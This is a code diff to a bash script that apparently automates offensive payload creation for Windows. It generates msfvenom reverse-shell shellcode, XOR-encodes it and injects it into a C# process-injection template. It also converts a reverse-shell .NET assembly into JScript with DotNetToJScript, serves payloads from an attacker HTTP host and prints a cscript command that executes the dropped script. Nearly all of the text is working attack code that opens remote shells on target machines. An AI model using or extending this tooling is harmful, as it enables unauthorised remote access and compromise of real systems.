@@ -43,18 +43,21 @@ compile_injection() {
     if [[ -z $target_build_dir ]]; then
         target_build_dir="build"
     fi
+    local payload_name=""
     if [[ $InjectionMethod != "DllInjection" ]]; then
         echo "Going to inject payload into $InjectionProcessName using method $InjectionMethod"
         payload=$(cat $encoded_payload_output)
         payload=$(escape_sed "$payload")
+        payload_name=$encoded_payload_output
+        payload_name=$(echo $payload_name | sed 's/^\.\///g')
         echo  "s/\{payload\}/$payload/g" > temp.sed
         sed -i -E -f temp.sed $injection_src_dir/Program.cs
         echo "Payload injected successfully"
     else
+        echo "DllInjection method selected"
         sed -i -E 's/\{payload\}//g' $injection_src_dir/Program.cs
         sed -i -E 's/injector\.Inject\(payload\);//g' $injection_src_dir/Program.cs
     fi
-    local payload_name=$payload_output
     local InjectionDownloadUrl="http://$http_ip:$http_port/$payload_name"
     echo "Injection Method: $InjectionMethod"
     sed -i -E 's/\{InjectionMethod\}/'"$InjectionMethod"'/g' $injection_src_dir/Program.cs
@@ -81,9 +84,14 @@ create_injection_payload_shellcode() {
     prepare_msfvenom
     local payload_format=csharp
     local payload_output="shellcode.cs"
+    if [[ ! -z $dotnet_target_platform ]] && [[ $dotnet_target_platform == "x86" ]]; then
+        payload_format=csharp_x86
+    fi
     generate_msfvenom_payload
     encode_msfvenom_xor_csharp
     compile_injection
+    unzip -o "$target_build_dir"
+    run_windows_reflection_powershell "$target_build_dir/$dotnet_project_name.exe"
  }
 
 create_injection_payload_dll() {
@@ -146,17 +154,20 @@ create_DotNetToJScript() {
     if [[ -z $payload_type ]]; then
         payload_type="windows/x64/shell_reverse_tcp"
     fi
+    local payload_type_local=$payload_type    
     if [[ -z $payload_output ]]; then
         payload_output="payload.cs"
     fi
-    msfvenom -p $payload_type LHOST=$host_ip LPORT=$host_port -f csharp -o $payload_output >> $trail_log
-    payload=$(cat $payload_output)
+    local payload_output_local="$payload_output"
+    msfvenom -p $payload_type_local LHOST=$host_ip LPORT=$host_port -f csharp -o $payload_output_local >> $trail_log
+    payload=$(cat $payload_output_local)
     payload=$(escape_sed "$payload")
     sed -i -E 's/\{payload\}/'"$payload"'/g' $dotnet_project_name/ExampleAssembly/ShellClass.cs
     sed -i -E "s/TestClass\.cs/ShellClass.cs/g" $dotnet_project_name/ExampleAssembly/ExampleAssembly.csproj
-    dotnet_command="msbuild"
+    local dotnet_command="msbuild"
+    local dotnet_target_platform="Any CPU"
     build_dotnet "$dotnet_project_name"
-    target_command="DotNetToJScript.exe ExampleAssembly.dll --lang=Jscript --ver=v4  -c ShellClass -o demo.js"
+    local target_command="DotNetToJScript.exe ExampleAssembly.dll --lang=Jscript --ver=v4  -c ShellClass -o demo.js"
     run_dotnet "$dotnet_project_name"
     generate_windows_download "$target_build_dir/demo.js" "C:\\Windows\\Temp\\demo.js"
     echo "cmd /c \"cscript.exe c:\\Windows\\Temp\\demo.js\""
